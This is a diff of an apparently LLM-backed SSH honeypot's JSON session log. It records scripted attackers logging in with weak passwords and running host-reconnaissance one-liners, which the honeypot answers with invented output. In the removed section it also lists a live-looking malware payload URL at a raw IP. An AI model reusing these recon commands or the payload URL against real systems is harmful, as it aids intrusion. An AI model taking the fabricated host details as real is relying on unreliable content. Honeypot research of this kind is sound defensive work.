@@ -1,5 +1,190 @@
 [
   {
+    "SessionId": "a616b387d9d4447e",
+    "StartedAt": "2026-12-15T12:47:38.6662456Z",
+    "EndedAt": "2026-12-15T12:48:02.0517357Z",
+    "DurationSeconds": 23.39,
+    "RemoteEndpoint": "118.69.71.241:49118",
+    "RemoteIp": "118.69.71.241",
+    "Username": "ubuntu",
+    "ClientVersion": "SSH-2.0-GoSSH_1.0",
+    "SshBanner": "SSH-2.0-OmegaBlack_Classified_Server_v1.0",
+    "AuthAccepted": true,
+    "AuthAttempts": [
+      {
+        "Username": "ubuntu",
+        "Password": "123qwe!@#",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 3,
+        "Accepted": true,
+        "AcceptanceReason": "harvest_threshold",
+        "Timestamp": "2026-12-15T12:47:41.991421Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-15T12:47:38.6662456Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OmegaBlack_Classified_Server_v1.0",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T12:47:41.991421Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "Username": "ubuntu",
+          "AuthMethod": "password",
+          "Password": "123qwe!@#",
+          "ConnectionAttemptNumber": 3,
+          "Accepted": true,
+          "AcceptanceReason": "harvest_threshold"
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T12:47:43.3174006Z",
+        "Event": "shell_session_start",
+        "Sequence": 3,
+        "ChannelId": "d4bb4301-4f5c-40f2-a859-9410bd24afda",
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "Username": "ubuntu",
+          "ClientVersion": "SSH-2.0-GoSSH_1.0",
+          "SshBanner": "SSH-2.0-OmegaBlack_Classified_Server_v1.0",
+          "State": "ExecOpened",
+          "DurationSeconds": 4.651155,
+          "TimeToCompromiseMs": 4651
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T12:47:43.3361162Z",
+        "Event": "command",
+        "Sequence": 4,
+        "ChannelId": "d4bb4301-4f5c-40f2-a859-9410bd24afda",
+        "ExchangeId": "a616b387d9d4447e:000001",
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "Username": "ubuntu",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "echo \u0022HOSTNAME:$(hostname 2\u003E/dev/null)\u0022; echo \u0022OS:$(. /etc/os-release 2\u003E/dev/null \u0026\u0026 echo $PRETTY_NAME)\u0022; echo \u0022KERNEL:$(uname -r 2\u003E/dev/null)\u0022; echo \u0022ARCH:$(uname -m 2\u003E/dev/null)\u0022; echo \u0022VIRT:$(systemd-detect-virt 2\u003E/dev/null || echo none)\u0022; echo \u0022CPU:$(grep -m1 \u0027model name\u0027 /proc/cpuinfo 2\u003E/dev/null | cut -d: -f2 | xargs)\u0022; echo \u0022CORES:$(nproc 2\u003E/dev/null)\u0022; echo \u0022RAM:$(free -h 2\u003E/dev/null | awk \u0027/^Mem:/ {print $2}\u0027)\u0022; echo \u0022SWAP:$(free -h 2\u003E/dev/null | awk \u0027/^Swap:/ {print $2}\u0027)\u0022; echo \u0022DISK:$(df -h / 2\u003E/dev/null | awk \u0027NR==2 {print $2\u0022 total, \u0022$3\u0022 used, \u0022$4\u0022 free (\u0022$5\u0022)\u0022}\u0027)\u0022; echo \u0022LOAD:$(cat /proc/loadavg 2\u003E/dev/null | cut -d\u0027 \u0027 -f1-3)\u0022; echo \u0022UPTIME:$(awk \u0027{print int($1/86400)\u0022d \u0022int(($1%86400)/3600)\u0022h \u0022int(($1%3600)/60)\u0022m\u0022}\u0027 /proc/uptime 2\u003E/dev/null)\u0022; echo \u0022IDENTITY:$(id 2\u003E/dev/null)\u0022; echo \u0022IPS:$(hostname -I 2\u003E/dev/null | xargs)\u0022; echo \u0022PROC_VERSION:$(cat /proc/version 2\u003E/dev/null | head -1)\u0022; echo \u0022PROC_STAT:$(head -1 /proc/stat 2\u003E/dev/null)\u0022; echo \u0022PROC_SELF_EXE:$(readlink /proc/self/exe 2\u003E/dev/null)\u0022; echo \u0022ARITH:$(echo $((7*6)))\u0022; echo \u0022PS_AUX:$(ps aux 2\u003E/dev/null | head -30)\u0022",
+          "CommandSequenceLatencyMs": 18,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 248,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T12:48:00.8904578Z",
+        "Event": "command_result",
+        "Sequence": 5,
+        "ChannelId": "d4bb4301-4f5c-40f2-a859-9410bd24afda",
+        "ExchangeId": "a616b387d9d4447e:000001",
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "Username": "ubuntu",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "echo \u0022HOSTNAME:$(hostname 2\u003E/dev/null)\u0022; echo \u0022OS:$(. /etc/os-release 2\u003E/dev/null \u0026\u0026 echo $PRETTY_NAME)\u0022; echo \u0022KERNEL:$(uname -r 2\u003E/dev/null)\u0022; echo \u0022ARCH:$(uname -m 2\u003E/dev/null)\u0022; echo \u0022VIRT:$(systemd-detect-virt 2\u003E/dev/null || echo none)\u0022; echo \u0022CPU:$(grep -m1 \u0027model name\u0027 /proc/cpuinfo 2\u003E/dev/null | cut -d: -f2 | xargs)\u0022; echo \u0022CORES:$(nproc 2\u003E/dev/null)\u0022; echo \u0022RAM:$(free -h 2\u003E/dev/null | awk \u0027/^Mem:/ {print $2}\u0027)\u0022; echo \u0022SWAP:$(free -h 2\u003E/dev/null | awk \u0027/^Swap:/ {print $2}\u0027)\u0022; echo \u0022DISK:$(df -h / 2\u003E/dev/null | awk \u0027NR==2 {print $2\u0022 total, \u0022$3\u0022 used, \u0022$4\u0022 free (\u0022$5\u0022)\u0022}\u0027)\u0022; echo \u0022LOAD:$(cat /proc/loadavg 2\u003E/dev/null | cut -d\u0027 \u0027 -f1-3)\u0022; echo \u0022UPTIME:$(awk \u0027{print int($1/86400)\u0022d \u0022int(($1%86400)/3600)\u0022h \u0022int(($1%3600)/60)\u0022m\u0022}\u0027 /proc/uptime 2\u003E/dev/null)\u0022; echo \u0022IDENTITY:$(id 2\u003E/dev/null)\u0022; echo \u0022IPS:$(hostname -I 2\u003E/dev/null | xargs)\u0022; echo \u0022PROC_VERSION:$(cat /proc/version 2\u003E/dev/null | head -1)\u0022; echo \u0022PROC_STAT:$(head -1 /proc/stat 2\u003E/dev/null)\u0022; echo \u0022PROC_SELF_EXE:$(readlink /proc/self/exe 2\u003E/dev/null)\u0022; echo \u0022ARITH:$(echo $((7*6)))\u0022; echo \u0022PS_AUX:$(ps aux 2\u003E/dev/null | head -30)\u0022",
+          "Response": "HOSTNAME:omegablack\r\nOS:OmegaBlack Compute OS 6.0\r\nKERNEL:5.15.144-omegablack\r\nARCH:x86_64\r\nVIRT:none\r\nCPU:Intel(R) Xeon(R) Platinum 8259CL CPU @ 2.50GHz\r\nCORES:96\r\nRAM:256Gi\r\nSWAP:16Gi\r\nDISK:1.8T total, 412G used, 1.3T free (24%)\r\nLOAD:3.24 3.18 2.95\r\nUPTIME:78d 8h 25m\r\nIDENTITY:uid=1001(ubuntu) gid=100(users) groups=100(users)\r\nIPS:192.168.1.100\r\nPROC_VERSION:Linux version 5.15.144-omegablack (build@omegablack) (gcc (Debian 4.4.5-8) 4.4.5) #1 SMP Tue Apr 9 10:12:00 UTC 2024\r\nPROC_STAT:cpu  34829122 18234 8271943 628491027 482190 0 127381 0 0 0\r\nPROC_SELF_EXE:/usr/bin/readlink\r\nARITH:42\r\nPS_AUX:USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\r\nroot         1  0.0  0.0  24024  2860 ?        Ss   Apr09   1:42 /sbin/init\r\nroot         2  0.0  0.0      0     0 ?        S    Apr09   0:01 [kthreadd]\r\nroot       812  0.0  0.0  15488  2940 ?        Ss   Apr09   0:43 /usr/sbin/cron\r\nroot       845  0.0  0.0  72308  5236 ?        Ss   Apr09   1:05 /usr/sbin/sshd\r\nroot       906  0.0  0.0  46580  3988 ?        Ss   Apr09   0:38 /usr/sbin/rsyslogd -n\r\nroot      1042  0.0  0.0  25448  3280 ?        Ss   Apr09   0:15 nginx: master process /usr/sbin/nginx\r\nwww-data  1043  0.0  0.0  25840  4720 ?        S    Apr09   2:12 nginx: worker process\r\nmysql     1120  0.2  0.3 1894200 812400 ?      Sl   Apr09 225:16 /usr/sbin/mysqld\r\nredis     1184  0.1  0.0  80860 12048 ?        Ssl  Apr09  95:23 /usr/bin/redis-server 127.0.0.1:6379\r\nroot      1268  0.0  0.0  42560  6100 ?        Ss   Apr09   0:51 /usr/bin/nvidia-persistenced\r\nubuntu   24501  0.0  0.0  88720  6040 ?        Ss   08:20   0:00 sshd: ubuntu@pts/0\r\nubuntu   24506  0.0  0.0  21232  4420 pts/0    Ss   08:20   0:00 -bash\r\nubuntu   24612  0.0  0.0  36640  3320 pts/0    R    08:25   0:00 ps aux\r\nubuntu   24613  0.0  0.0  12748  1100 pts/0    S    08:25   0:00 head -30",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "llm",
+          "FailedCommand": false,
+          "ResponseDurationMs": 17553,
+          "PromptTokens": 4119,
+          "CompletionTokens": 892,
+          "TuringMultiplier": 3.51
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T12:48:00.9109372Z",
+        "Event": "shell_session_end",
+        "Sequence": 6,
+        "ChannelId": "d4bb4301-4f5c-40f2-a859-9410bd24afda",
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "Username": "ubuntu",
+          "ClientVersion": "SSH-2.0-GoSSH_1.0",
+          "SshBanner": "SSH-2.0-OmegaBlack_Classified_Server_v1.0",
+          "State": "ExecCompleted",
+          "DurationSeconds": 22.2446918
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T12:48:02.0517357Z",
+        "Event": "session_end",
+        "Sequence": 7,
+        "Data": {
+          "RemoteEndpoint": "118.69.71.241:49118",
+          "ClientVersion": "SSH-2.0-GoSSH_1.0",
+          "SshBanner": "SSH-2.0-OmegaBlack_Classified_Server_v1.0",
+          "State": "Disconnected",
+          "DurationSeconds": 23.3854906
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 4651,
+    "CommandCount": 1,
+    "Commands": [
+      {
+        "Sequence": 4,
+        "ChannelId": "d4bb4301-4f5c-40f2-a859-9410bd24afda",
+        "ExchangeId": "a616b387d9d4447e:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "echo \u0022HOSTNAME:$(hostname 2\u003E/dev/null)\u0022; echo \u0022OS:$(. /etc/os-release 2\u003E/dev/null \u0026\u0026 echo $PRETTY_NAME)\u0022; echo \u0022KERNEL:$(uname -r 2\u003E/dev/null)\u0022; echo \u0022ARCH:$(uname -m 2\u003E/dev/null)\u0022; echo \u0022VIRT:$(systemd-detect-virt 2\u003E/dev/null || echo none)\u0022; echo \u0022CPU:$(grep -m1 \u0027model name\u0027 /proc/cpuinfo 2\u003E/dev/null | cut -d: -f2 | xargs)\u0022; echo \u0022CORES:$(nproc 2\u003E/dev/null)\u0022; echo \u0022RAM:$(free -h 2\u003E/dev/null | awk \u0027/^Mem:/ {print $2}\u0027)\u0022; echo \u0022SWAP:$(free -h 2\u003E/dev/null | awk \u0027/^Swap:/ {print $2}\u0027)\u0022; echo \u0022DISK:$(df -h / 2\u003E/dev/null | awk \u0027NR==2 {print $2\u0022 total, \u0022$3\u0022 used, \u0022$4\u0022 free (\u0022$5\u0022)\u0022}\u0027)\u0022; echo \u0022LOAD:$(cat /proc/loadavg 2\u003E/dev/null | cut -d\u0027 \u0027 -f1-3)\u0022; echo \u0022UPTIME:$(awk \u0027{print int($1/86400)\u0022d \u0022int(($1%86400)/3600)\u0022h \u0022int(($1%3600)/60)\u0022m\u0022}\u0027 /proc/uptime 2\u003E/dev/null)\u0022; echo \u0022IDENTITY:$(id 2\u003E/dev/null)\u0022; echo \u0022IPS:$(hostname -I 2\u003E/dev/null | xargs)\u0022; echo \u0022PROC_VERSION:$(cat /proc/version 2\u003E/dev/null | head -1)\u0022; echo \u0022PROC_STAT:$(head -1 /proc/stat 2\u003E/dev/null)\u0022; echo \u0022PROC_SELF_EXE:$(readlink /proc/self/exe 2\u003E/dev/null)\u0022; echo \u0022ARITH:$(echo $((7*6)))\u0022; echo \u0022PS_AUX:$(ps aux 2\u003E/dev/null | head -30)\u0022",
+        "Timestamp": "2026-12-15T12:47:43.3361162Z",
+        "CommandSequenceLatencyMs": 18,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 248,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T12:48:00.8904578Z",
+        "Response": "HOSTNAME:omegablack\r\nOS:OmegaBlack Compute OS 6.0\r\nKERNEL:5.15.144-omegablack\r\nARCH:x86_64\r\nVIRT:none\r\nCPU:Intel(R) Xeon(R) Platinum 8259CL CPU @ 2.50GHz\r\nCORES:96\r\nRAM:256Gi\r\nSWAP:16Gi\r\nDISK:1.8T total, 412G used, 1.3T free (24%)\r\nLOAD:3.24 3.18 2.95\r\nUPTIME:78d 8h 25m\r\nIDENTITY:uid=1001(ubuntu) gid=100(users) groups=100(users)\r\nIPS:192.168.1.100\r\nPROC_VERSION:Linux version 5.15.144-omegablack (build@omegablack) (gcc (Debian 4.4.5-8) 4.4.5) #1 SMP Tue Apr 9 10:12:00 UTC 2024\r\nPROC_STAT:cpu  34829122 18234 8271943 628491027 482190 0 127381 0 0 0\r\nPROC_SELF_EXE:/usr/bin/readlink\r\nARITH:42\r\nPS_AUX:USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\r\nroot         1  0.0  0.0  24024  2860 ?        Ss   Apr09   1:42 /sbin/init\r\nroot         2  0.0  0.0      0     0 ?        S    Apr09   0:01 [kthreadd]\r\nroot       812  0.0  0.0  15488  2940 ?        Ss   Apr09   0:43 /usr/sbin/cron\r\nroot       845  0.0  0.0  72308  5236 ?        Ss   Apr09   1:05 /usr/sbin/sshd\r\nroot       906  0.0  0.0  46580  3988 ?        Ss   Apr09   0:38 /usr/sbin/rsyslogd -n\r\nroot      1042  0.0  0.0  25448  3280 ?        Ss   Apr09   0:15 nginx: master process /usr/sbin/nginx\r\nwww-data  1043  0.0  0.0  25840  4720 ?        S    Apr09   2:12 nginx: worker process\r\nmysql     1120  0.2  0.3 1894200 812400 ?      Sl   Apr09 225:16 /usr/sbin/mysqld\r\nredis     1184  0.1  0.0  80860 12048 ?        Ssl  Apr09  95:23 /usr/bin/redis-server 127.0.0.1:6379\r\nroot      1268  0.0  0.0  42560  6100 ?        Ss   Apr09   0:51 /usr/bin/nvidia-persistenced\r\nubuntu   24501  0.0  0.0  88720  6040 ?        Ss   08:20   0:00 sshd: ubuntu@pts/0\r\nubuntu   24506  0.0  0.0  21232  4420 pts/0    Ss   08:20   0:00 -bash\r\nubuntu   24612  0.0  0.0  36640  3320 pts/0    R    08:25   0:00 ps aux\r\nubuntu   24613  0.0  0.0  12748  1100 pts/0    S    08:25   0:00 head -30",
+        "ResponseDurationMs": 17553,
+        "PromptTokens": 4119,
+        "CompletionTokens": 892,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 3.51,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1082 System Information Discovery",
+        "InferredObjective": "Profile host hardware capabilities, CPU cores, RAM, and distribution baseline"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution"
+    ],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 22
+  },
+  {
     "SessionId": "0365aa59a276489e",
     "StartedAt": "2026-12-15T09:16:26.9185271Z",
     "EndedAt": "2026-12-15T09:16:28.7269061Z",
@@ -1547597,1002 +1547782,6 @@
         "AssetValuePerceptionScore": 26,
         "HasResponse": true,
         "ResponseTimestamp": "2026-11-12T06:51:44.7559141Z",
-        "Response": "",
-        "ResponseDurationMs": 0,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution",
-          "Command and Control"
-        ],
-        "MitreTechnique": "T1105 Ingress Tool Transfer",
-        "InferredObjective": "Stage and launch detached background malware loader via HTTP or raw TCP socket"
-      }
-    ],
-    "TacticsObserved": [
-      "Execution",
-      "Discovery",
-      "Command and Control"
-    ],
-    "PayloadUrls": [
-      "http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG"
-    ],
-    "PersistenceVectors": [],
-    "RiskScore": 76
-  },
-  {
-    "SessionId": "58e75491eb1244d5",
-    "StartedAt": "2026-11-12T06:45:52.2916949Z",
-    "EndedAt": "2026-11-12T06:46:48.9033386Z",
-    "DurationSeconds": 56.61,
-    "RemoteEndpoint": "77.239.124.79:55106",
-    "RemoteIp": "77.239.124.79",
-    "Username": "ubuntu",
-    "ClientVersion": "SSH-2.0-Go",
-    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-    "AuthAccepted": true,
-    "AuthAttempts": [
-      {
-        "Username": "ubuntu",
-        "Password": "Ubuntu@123",
-        "AuthMethod": "password",
-        "ConnectionAttemptNumber": 3,
-        "Accepted": true,
-        "AcceptanceReason": "harvest_threshold",
-        "Timestamp": "2026-11-12T06:45:57.6876265Z"
-      }
-    ],
-    "Timeline": [
-      {
-        "Timestamp": "2026-11-12T06:45:52.2916949Z",
-        "Event": "session_start",
-        "Sequence": 1,
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "ClientVersion": "pending",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ConnectionAccepted"
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:45:57.6876265Z",
-        "Event": "auth_attempt",
-        "Sequence": 2,
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "AuthMethod": "password",
-          "Password": "Ubuntu@123",
-          "ConnectionAttemptNumber": 3,
-          "Accepted": true,
-          "AcceptanceReason": "harvest_threshold"
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:45:59.2779047Z",
-        "Event": "shell_session_start",
-        "Sequence": 3,
-        "ChannelId": "51a44a4e-4b3c-4665-934a-25446bb29fd3",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 6.9862098,
-          "TimeToCompromiseMs": 6986
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:45:59.2984724Z",
-        "Event": "command",
-        "Sequence": 4,
-        "ChannelId": "51a44a4e-4b3c-4665-934a-25446bb29fd3",
-        "ExchangeId": "58e75491eb1244d5:000001",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "uname -s -v -n -r -m",
-          "CommandSequenceLatencyMs": 20,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "DiscoveryDepthScore": 1,
-          "SemanticComplexity": 6,
-          "AssetValuePerceptionScore": 8,
-          "MitreAttackTechniques": [
-            "Execution",
-            "Discovery"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:45:59.3239965Z",
-        "Event": "command_result",
-        "Sequence": 5,
-        "ChannelId": "51a44a4e-4b3c-4665-934a-25446bb29fd3",
-        "ExchangeId": "58e75491eb1244d5:000001",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "uname -s -v -n -r -m",
-          "Response": "Linux omegablack 5.15.144-omegablack #1 SMP x86_64",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 4,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:45:59.3325702Z",
-        "Event": "shell_session_end",
-        "Sequence": 6,
-        "ChannelId": "51a44a4e-4b3c-4665-934a-25446bb29fd3",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 7.040877
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:04.242736Z",
-        "Event": "shell_session_start",
-        "Sequence": 7,
-        "ChannelId": "9b839c33-3627-4f26-868e-7fb219343c68",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 11.9510411,
-          "TimeToCompromiseMs": 11951
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:04.2518462Z",
-        "Event": "command",
-        "Sequence": 8,
-        "ChannelId": "9b839c33-3627-4f26-868e-7fb219343c68",
-        "ExchangeId": "58e75491eb1244d5:000002",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 2,
-          "ShellMessageNumber": 1,
-          "Command": "nproc 2\u003E/dev/null || grep -c ^processor /proc/cpuinfo",
-          "CommandSequenceLatencyMs": 9,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "SemanticComplexity": 11,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:04.2596087Z",
-        "Event": "command_result",
-        "Sequence": 9,
-        "ChannelId": "9b839c33-3627-4f26-868e-7fb219343c68",
-        "ExchangeId": "58e75491eb1244d5:000002",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 2,
-          "ShellMessageNumber": 1,
-          "Command": "nproc 2\u003E/dev/null || grep -c ^processor /proc/cpuinfo",
-          "Response": "96",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 0,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:04.2659898Z",
-        "Event": "shell_session_end",
-        "Sequence": 10,
-        "ChannelId": "9b839c33-3627-4f26-868e-7fb219343c68",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 11.9742975
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:05.58714Z",
-        "Event": "shell_session_start",
-        "Sequence": 11,
-        "ChannelId": "d61b3f81-1ce5-4c41-8b8c-37d28864300c",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 13.2954451,
-          "TimeToCompromiseMs": 13295
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:05.5930908Z",
-        "Event": "command",
-        "Sequence": 12,
-        "ChannelId": "d61b3f81-1ce5-4c41-8b8c-37d28864300c",
-        "ExchangeId": "58e75491eb1244d5:000003",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 3,
-          "ShellMessageNumber": 1,
-          "Command": "uptime 2\u003E/dev/null | awk -F\u0027( up |,|load)\u0027 \u0027{gsub(/^[ \\t]\u002B|[ \\t]\u002B$/,\u0022\u0022,$2); print $2}\u0027 | head -n1",
-          "CommandSequenceLatencyMs": 5,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "DiscoveryDepthScore": 1,
-          "SemanticComplexity": 33,
-          "AssetValuePerceptionScore": 8,
-          "MitreAttackTechniques": [
-            "Execution",
-            "Discovery"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:05.6025456Z",
-        "Event": "command_result",
-        "Sequence": 13,
-        "ChannelId": "d61b3f81-1ce5-4c41-8b8c-37d28864300c",
-        "ExchangeId": "58e75491eb1244d5:000003",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 3,
-          "ShellMessageNumber": 1,
-          "Command": "uptime 2\u003E/dev/null | awk -F\u0027( up |,|load)\u0027 \u0027{gsub(/^[ \\t]\u002B|[ \\t]\u002B$/,\u0022\u0022,$2); print $2}\u0027 | head -n1",
-          "Response": "111 days",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 1,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:05.6086185Z",
-        "Event": "shell_session_end",
-        "Sequence": 14,
-        "ChannelId": "d61b3f81-1ce5-4c41-8b8c-37d28864300c",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 13.3169259
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:07.272743Z",
-        "Event": "shell_session_start",
-        "Sequence": 15,
-        "ChannelId": "7de853d8-f2f4-4f27-8ef4-bdc09601e5e5",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 14.9810481,
-          "TimeToCompromiseMs": 14981
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:07.2798342Z",
-        "Event": "command",
-        "Sequence": 16,
-        "ChannelId": "7de853d8-f2f4-4f27-8ef4-bdc09601e5e5",
-        "ExchangeId": "58e75491eb1244d5:000004",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 4,
-          "ShellMessageNumber": 1,
-          "Command": "LC_ALL=C lscpu | awk -F: \u0027/Model name/ {gsub(/^[ \\t]\u002B/, \u0022\u0022, $2); print $2; exit}\u0027",
-          "CommandSequenceLatencyMs": 7,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "SemanticComplexity": 24,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:07.2900656Z",
-        "Event": "command_result",
-        "Sequence": 17,
-        "ChannelId": "7de853d8-f2f4-4f27-8ef4-bdc09601e5e5",
-        "ExchangeId": "58e75491eb1244d5:000004",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 4,
-          "ShellMessageNumber": 1,
-          "Command": "LC_ALL=C lscpu | awk -F: \u0027/Model name/ {gsub(/^[ \\t]\u002B/, \u0022\u0022, $2); print $2; exit}\u0027",
-          "Response": "Intel(R) Xeon(R) Platinum 8259CL CPU @ 2.50GHz",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 0,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:07.2976224Z",
-        "Event": "shell_session_end",
-        "Sequence": 18,
-        "ChannelId": "7de853d8-f2f4-4f27-8ef4-bdc09601e5e5",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 15.0059297
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:08.6043548Z",
-        "Event": "shell_session_start",
-        "Sequence": 19,
-        "ChannelId": "f00b3561-a12d-42c1-b2f6-beaa468e7f57",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
